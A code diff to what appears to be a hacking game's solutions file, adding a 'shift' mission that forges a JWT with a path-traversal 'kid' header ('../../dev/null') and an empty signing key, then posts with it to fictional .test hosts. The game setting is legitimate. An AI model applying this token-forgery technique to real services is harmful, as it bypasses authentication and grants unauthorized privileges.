@@ -161,6 +161,11 @@ export const solutions: Record<string, (game: Game) => void> = {
     run(g, 'curl -d "pin=31285" http://bridge-3.zaton.test/run');
     run(g, 'curl -d "pin=67904" http://garage-1.zaton.test/run');
   },
+  shift: (g) => {
+    run(g, `T=$(jwt sign '{"alg":"HS256","kid":"../../dev/null"}' '{"role":"officer"}' '')`);
+    run(g, 'curl -X POST -H "Authorization: Bearer $T" http://duty.zaton.test/radio/J05');
+    run(g, 'curl -X POST -H "Authorization: Bearer $T" http://duty.zaton.test/trucks/J14-J15');
+  },
 };
 
 /** What to do on the road when lights are not all there is. Found by trying, kept because it works from most moments. */
@@ -172,6 +177,7 @@ export const plans: Record<string, { plan: Step[]; lead?: number }> = {
   rubbish: { plan: [[-6.5, 'truck', 'J04-J10'], [-5, 'truck', 'J22-J21']] },
   doors: { plan: [[2.25, 'garage', 'G1']] },
   factory: { plan: [[2.75, 'bridge', 'B3'], [4.5, 'garage', 'G1']] },
+  shift: { plan: [[-4.75, 'truck', 'J22-J23'], [1.5, 'radio', 'J04']] },
 };
 
 /** A mission with several ways has a solution for each: `id/way`. */
